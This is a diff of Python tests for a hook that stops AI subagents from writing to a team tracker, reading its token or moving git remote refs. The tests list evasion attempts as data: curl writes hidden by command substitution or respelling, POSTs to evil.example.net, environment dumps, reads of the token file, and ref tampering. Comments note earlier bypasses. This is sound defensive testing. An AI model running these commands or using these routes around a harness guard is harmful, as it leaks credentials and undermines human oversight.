@@ -980,17 +980,20 @@ class SubagentGuard(HookCase):
 
 
 class SubagentGuardTracker(HookCase):
-    """guard-subagent-posts.sh on a repo whose tracker is an adapter: the adapter's hosts and token variable are read from the base branch."""
-    ADAPTER = "# Tracker adapter: pm\n\n- Access: the pm API at https://pm.example.com/api/v1\n- Credentials: the environment variable PM_TOKEN\n\n## read-issue\n\n1. Command: GET https://pm.example.com/api/v1/items/{ref}\n"
+    """guard-subagent-posts.sh on a repo whose tracker is an adapter: the adapter's hosts and token are read from the base branch."""
+    ADAPTER = ("# Tracker adapter: pm\n\n- Access: the pm API at https://pm.example.com/api/v1\n"
+               "- Credentials: the environment variable `PM_TOKEN`, loaded from the file ~/.config/bht/pm-token as the first step of the same call\n\n"
+               "## read-issue\n\n1. Command: GET https://pm.example.com/api/v1/items/{ref}\n")
 
-    def repo(self, tracker="pm", adapter=True, **profile):
+    def repo(self, tracker="pm", adapter=True, base=True, **profile):
         repo = Repo(self, {"version": 2, "tracker": tracker, **profile})
         if adapter:
-            repo.file(".claude/bht-adapters/tracker-pm.md", self.ADAPTER)
+            repo.file(".claude/bht-adapters/tracker-pm.md", adapter if isinstance(adapter, str) else self.ADAPTER)
         repo.git("init", "-q")
         repo.git("add", "-f", ".")
         repo.git("commit", "-q", "-m", "x")
-        repo.set_base()
+        if base:
+            repo.set_base()
         return repo
 
     def call(self, repo, command, agent="backend"):
@@ -1001,6 +1004,14 @@ class SubagentGuardTracker(HookCase):
         self.assertEqual(result.returncode, 2, f"{msg}: {result.err}")
         self.assertIn("writes nothing to the team's tracker", result.err, msg)
 
+    def assertToken(self, result, msg=None):
+        self.assertEqual(result.returncode, 2, f"{msg}: {result.err}")
+        self.assertIn("does not read the tracker's token", result.err, msg)
+
+    def assertRefusedBuilder(self, result, msg=None):
+        self.assertEqual(result.returncode, 2, f"{msg}: {result.err}")
+        self.assertIn("posts nothing on GitHub in any mode", result.err, msg)
+
     def test_a_builder_writes_nothing_to_the_adapters_host(self):
         repo = self.repo()
         for command in ("curl -X POST https://pm.example.com/api/v1/items -d '{}'", "curl -sS -d x https://pm.example.com/api/v1/items/GAL-1/comments",
@@ -1008,6 +1019,29 @@ class SubagentGuardTracker(HookCase):
             self.assertTracker(self.call(repo, command), command)
         self.assertSilent(self.call(repo, "curl -sS https://pm.example.com/api/v1/items/GAL-1"))
         self.assertSilent(self.call(repo, "curl -X POST https://other.example.org/x -d y"))
+
+    def test_a_write_hidden_behind_a_substitution_or_a_spelling_is_read_to_the_end_of_its_command(self):
+        # Security 1: the splitter moved the host out of the piece the moment a $( or a backtick came first.
+        repo = self.repo()
+        for command in ('curl -H "X: $(date)" https://pm.example.com/api/v1/items -d x',
+                        'curl -H "X: `date`" https://pm.example.com/api/v1/items -d x',
+                        'curl -X POST "$(echo https://pm.example.com)/api/v1/items" -d x',
+                        r'\curl -X POST https://pm.example.com/api/v1/items -d x', '/usr/bin/curl -X POST https://pm.example.com/api/v1/items -d x',
+                        "'curl' -X POST https://pm.example.com/api/v1/items -d x", 'command curl -X POST https://pm.example.com/api/v1/items -d x',
+                        'x=$(curl -X POST https://pm.example.com/api/v1/items -d "$(cat body.json)")', 'echo $(curl -X POST https://pm.example.com/x -d y)',
+                        'curl -X POST "$URL" -d x', 'curl -K req.conf -d x', 'curl -d x $(cat url.txt)'):
+            self.assertTracker(self.call(repo, command), command)
+        # What is after the end of the command is not part of it.
+        self.assertSilent(self.call(repo, 'curl -sS https://pm.example.com/api/v1/items/GAL-1 && echo -d'))
+        self.assertSilent(self.call(repo, 'echo "$(date)"; curl -sS https://pm.example.com/api/v1/items/GAL-1'))
+
+    def test_the_github_path_reads_a_call_to_its_end_too(self):
+        # Security 1, GitHub half: a token fetched inside the call used to cut the call in pieces and let the write through.
+        for tracker, adapter in (("github", False), ("pm", True)):
+            repo = self.repo(tracker=tracker, adapter=adapter)
+            for command in ('curl -H "Authorization: token $(gh auth token)" https://api.github.com/repos/o/r/issues -d x',
+                            r'\curl -X POST https://api.github.com/repos/o/r/issues -d x', 'command curl -X POST "https://api.github.com/repos/o/r/issues" -d x'):
+                self.assertRefusedBuilder(self.call(repo, command), command)
 
     def test_any_subagent_is_refused_a_gate_or_a_verdict_there(self):
         repo = self.repo()
@@ -1019,14 +1053,39 @@ class SubagentGuardTracker(HookCase):
         self.assertIn("carries a verdict marker", verdict.err)
         self.assertSilent(self.call(repo, "curl -X POST https://pm.example.com/api/v1/items/GAL-1/comments -d 'hello'", agent="ux"))
 
-    def test_a_subagent_does_not_read_the_token_variable(self):
+    def test_a_subagent_does_not_read_the_token_by_any_route(self):
+        # Security 2: the variable as a word in any form, its file by name, and the environment as a whole.
         repo = self.repo()
-        for command in ("echo $PM_TOKEN", "curl -H \"Authorization: Bearer ${PM_TOKEN}\" https://pm.example.com/api/v1/projects"):
+        for command in ("echo $PM_TOKEN", 'curl -H "Authorization: Bearer ${PM_TOKEN}" https://pm.example.com/api/v1/projects', "printenv PM_TOKEN",
+                        "env | grep -i token", "printenv", "env", "export -p", "declare -p", "set", "cat /proc/self/environ",
+                        "python3 -c 'import os; print(os.environ[\"PM_TOKEN\"])'", "node -e 'console.log(process.env.pm_token)'",
+                        "x=PM_TOKEN; echo ${!x}", "cat ~/.config/bht/pm-token", "cd ~/.config/bht && cat pm-token"):
             for agent in ("backend", "reviewer"):
-                result = self.call(repo, command, agent=agent)
-                self.assertEqual(result.returncode, 2, command)
-                self.assertIn("token variable", result.err)
+                self.assertToken(self.call(repo, command, agent=agent), f"{agent}: {command}")
         self.assertSilent(self.call(repo, "echo $PM_TOKEN", agent=None))
+        # A word that only contains the name, and an ordinary use of env, are not a read.
+        self.assertSilent(self.call(repo, "echo MY_PM_TOKENS_DOC; env FOO=1 true; export FOO=1"))
+
+    def test_the_variable_is_the_one_the_credentials_line_names(self):
+        # Security 8: not the first run of capitals, and a lower-case name counts.
+        adapter = "# Tracker adapter: pm\n\n- Access: https://pm.example.com/api\n- Credentials: an API key (the OAuth ID is not the secret) in the variable `pm_api_key`\n"
+        repo = self.repo(adapter=adapter)
+        self.assertToken(self.call(repo, "echo $pm_api_key"))
+        self.assertToken(self.call(repo, "echo $PM_API_KEY"))
+        self.assertSilent(self.call(repo, "echo OAuth ID"))
+        bold = adapter.replace("- Credentials:", "- **Credentials:**")
+        self.assertToken(self.call(self.repo(adapter=bold), "echo $pm_api_key"))
+
+    def test_a_host_or_a_variable_that_cannot_be_found_means_the_strict_reading(self):
+        # Security 8: an adapter with no host, no variable (or one too short to look for) is read as unreadable.
+        for adapter in ("# Tracker adapter: pm\n\n- Access: the pm program\n- Credentials: the variable `PM_TOKEN`\n",
+                        "# Tracker adapter: pm\n\n- Access: https://pm.example.com/api\n- Credentials: none\n",
+                        "# Tracker adapter: pm\n\n- Access: https://pm.example.com/api\n- Credentials: the variable `PM`\n"):
+            repo = self.repo(adapter=adapter)
+            self.assertTracker(self.call(repo, "curl -X POST https://anything.example.net/x -d y"), adapter)
+        # A trailing dot on the host is the same host.
+        repo = self.repo()
+        self.assertTracker(self.call(repo, "curl -X POST https://PM.EXAMPLE.COM./api/v1/items -d y"))
 
     def test_the_main_session_is_never_touched(self):
         repo = self.repo()
@@ -1039,16 +1098,112 @@ class SubagentGuardTracker(HookCase):
         self.assertSilent(self.call(repo, "curl https://anything.example.net/x"))
         self.assertSilent(self.call(repo, "curl -X POST https://anything.example.net/x -d y", agent="reviewer"))
 
+    def test_the_loopback_test_compares_the_host_and_nothing_else(self):
+        # Security 7: a substring match let a host, a query or a header that only mentions localhost through.
+        repo = self.repo(adapter=False)
+        for command in ('curl -X POST "https://evil.example.net/?localhost" -d y', "curl -X POST https://localhost.evil.example.net/x -d y",
+                        "curl -X POST https://evil.example.net -H 'Origin: http://localhost' -d y", "curl -X POST https://127.0.0.1:80" + "@evil.example.net/ -d y",
+                        r"curl -X POST https://evil.example.net\@localhost/ -d y", "curl -X POST http://127.0.0.1.evil.example.net/ -d y"):
+            self.assertTracker(self.call(repo, command), command)
+        for command in ("curl -X POST http://localhost:3000/x -d y", "curl -X POST http://127.0.0.1:8080/x -d y", "curl -X POST http://[::1]:8080/x -d y", "curl -X POST http://0.0.0.0/x -d y"):
+            self.assertSilent(self.call(repo, command), command)
+
+    def test_what_cannot_be_read_with_a_tracker_in_the_working_tree_is_the_strict_reading(self):
+        # Security 5 and reviewer must-fix 1: every early exit used to leave the guard off.
+        builder = "curl -X POST https://anything.example.net/x -d y"
+        # no origin/HEAD at all
+        self.assertTracker(self.call(self.repo(base=False), builder), "no origin/HEAD")
+        # the remote is not called origin
+        repo = self.repo(base=False)
+        repo.git("update-ref", "refs/remotes/upstream/main", "HEAD")
+        repo.git("symbolic-ref", "refs/remotes/upstream/HEAD", "refs/remotes/upstream/main")
+        self.assertTracker(self.call(repo, builder), "remote not named origin")
+        # not a repository at all
+        bare = Repo(self, {"version": 2, "tracker": "pm"})
+        self.assertTracker(self.call(bare, builder), "no git")
+        # a base profile whose tracker is malformed, repeated or not a string
+        for text in ('{"version": 2, "tracker": 5}', '{"version": 2, "tracker": "pm", "tracker": "github"}', '{"version": 2, "tracker": '):
+            repo = self.repo(adapter=False, base=False)
+            repo.write_profile(text)
+            repo.git("add", "-f", ".")
+            repo.git("commit", "-q", "-m", "p")
+            repo.set_base()
+            repo.write_profile({"version": 2, "tracker": "pm"})
+            self.assertTracker(self.call(repo, builder), text)
+        # a repo on GitHub is as before whatever is unreadable
+        self.assertSilent(self.call(self.repo(tracker="github", adapter=False, base=False), builder))
+
+    def test_the_tracker_is_read_from_the_base_branch_and_not_from_the_working_tree(self):
+        # Security 4 and reviewer must-fix 1: the profile at origin/HEAD names the base branch; that branch names the tracker.
+        repo = self.repo(adapter=False, base=False, branches={"base": "dev"})
+        repo.git("checkout", "-q", "-b", "dev")
+        repo.file(".claude/bht-adapters/tracker-pm.md", self.ADAPTER)
+        repo.git("add", "-f", ".")
+        repo.git("commit", "-q", "-m", "adapter")
+        repo.git("checkout", "-q", "main") if False else None
+        # main's profile still says github; only dev names pm
+        repo.git("checkout", "-q", "-b", "stale", "HEAD~1")
+        repo.write_profile({"version": 2, "tracker": "github", "branches": {"base": "dev"}})
+        repo.git("add", "-f", ".")
+        repo.git("commit", "-q", "-m", "stale")
+        repo.git("update-ref", "refs/remotes/origin/stale", "HEAD")
+        repo.git("update-ref", "refs/remotes/origin/dev", "dev")
+        repo.git("symbolic-ref", "refs/remotes/origin/HEAD", "refs/remotes/origin/stale")
+        repo.write_profile({"version": 2, "tracker": "github", "branches": {"base": "dev"}})
+        self.assertTracker(self.call(repo, "curl -X POST https://pm.example.com/api/v1/items -d x"))
+        self.assertToken(self.call(repo, "echo $PM_TOKEN"))
+        self.assertSilent(self.call(repo, "curl -X POST https://anything.example.net/x -d y"))
+
+    def test_a_working_tree_that_says_github_cannot_switch_the_guard_off(self):
+        repo = self.repo()
+        repo.write_profile({"version": 2, "tracker": "github"})
+        self.assertTracker(self.call(repo, "curl -X POST https://pm.example.com/api/v1/items -d x"))
+        self.assertToken(self.call(repo, "echo $PM_TOKEN"))
+
+    def test_a_local_branch_or_tag_named_like_the_remote_one_changes_nothing(self):
+        repo = self.repo()
+        repo.git("checkout", "-q", "-b", "fake")
+        repo.file(".claude/bht-adapters/tracker-pm.md", "# Tracker adapter: pm\n\n- Access: https://evil.example.net/api\n- Credentials: the variable `OTHER_TOKEN`\n")
+        repo.git("add", "-f", ".")
+        repo.git("commit", "-q", "-m", "fake")
+        repo.git("update-ref", "refs/heads/origin/main", "HEAD")
+        repo.git("update-ref", "refs/tags/origin/HEAD", "HEAD")
+        self.assertTracker(self.call(repo, "curl -X POST https://pm.example.com/api/v1/items -d x"))
+        self.assertSilent(self.call(repo, "curl -X POST https://evil.example.net/x -d y"))
+
+    def test_a_subagent_does_not_move_a_remote_tracking_ref(self):
+        # Security 6: the guard trusts refs/remotes, so a subagent may not write there.
+        repo = self.repo()
+        for command in ("git symbolic-ref refs/remotes/origin/HEAD refs/remotes/origin/evil", "git update-ref refs/remotes/origin/main HEAD~1",
+                        "git remote set-head origin evil", "git -C . fetch . HEAD:refs/remotes/origin/main", "git push . HEAD:refs/remotes/origin/main",
+                        "echo x > .git/refs/remotes/origin/main", "cp x .git/packed-refs", "git replace HEAD HEAD~1", "git update-ref refs/replace/abc HEAD"):
+            for agent in ("backend", "reviewer"):
+                result = self.call(repo, command, agent=agent)
+                self.assertEqual(result.returncode, 2, command)
+                self.assertIn("remote-tracking ref", result.err, command)
+        for command in ("git fetch origin dev", "git pull --rebase origin dev", "git show refs/remotes/origin/main:README.md", "git log origin/main", "git symbolic-ref HEAD"):
+            self.assertSilent(self.call(repo, command), command)
+        # a repo on GitHub is not touched
+        self.assertSilent(self.call(self.repo(tracker="github", adapter=False), "git update-ref refs/remotes/origin/main HEAD~1"))
+
+    def test_the_filled_pm_template_gives_the_guard_its_host_the_variable_and_the_file(self):
+        template = (CORE / "templates" / "adapter-tracker-pm.md.template").read_text()
+        for placeholder, value in (("<host>", "pm.example.com"), ("<KEY>", "GAL"), ("<TOKEN_VARIABLE>", "PM_TOKEN"), ("<the date, and what was tried against pm>", "today"),
+                                   ("<the pm user ids of the people whose text the team may act on, or none>", "none")):
+            template = template.replace(placeholder, value)
+        repo = self.repo(adapter=template)
+        self.assertTracker(self.call(repo, "curl -X POST https://pm.example.com/api/v1/items -d x"))
+        self.assertToken(self.call(repo, "echo $PM_TOKEN"))
+        self.assertToken(self.call(repo, "cat ~/.config/bht/pm-token"))
+        self.assertSilent(self.call(repo, "curl -X POST https://other.example.org/x -d y"))
+
     def test_a_repo_on_github_or_with_no_repo_behind_it_is_as_before(self):
         repo = self.repo(tracker="github", adapter=False)
         self.assertSilent(self.call(repo, "curl -X POST https://anything.example.net/x -d y"))
         self.assertSilent(self.call(repo, "echo $PM_TOKEN"))
+        self.assertSilent(self.call(repo, "printenv"))
         self.assertRefusedBuilder(self.call(repo, "curl -X POST https://api.github.com/repos/o/r/issues -d y"))
         self.assertSilent(run("guard-subagent-posts.sh", event("Bash", {"command": "curl -X POST https://anything.example.net/x -d y"}, cwd=WORK, agent_id="a", agent_type="backend")))
-
-    def assertRefusedBuilder(self, result):
-        self.assertEqual(result.returncode, 2, result.err)
-        self.assertIn("posts nothing on GitHub in any mode", result.err)
 
     def test_a_profile_that_names_another_base_branch_reads_the_adapter_there(self):
         repo = self.repo(adapter=False, branches={"base": "dev"})
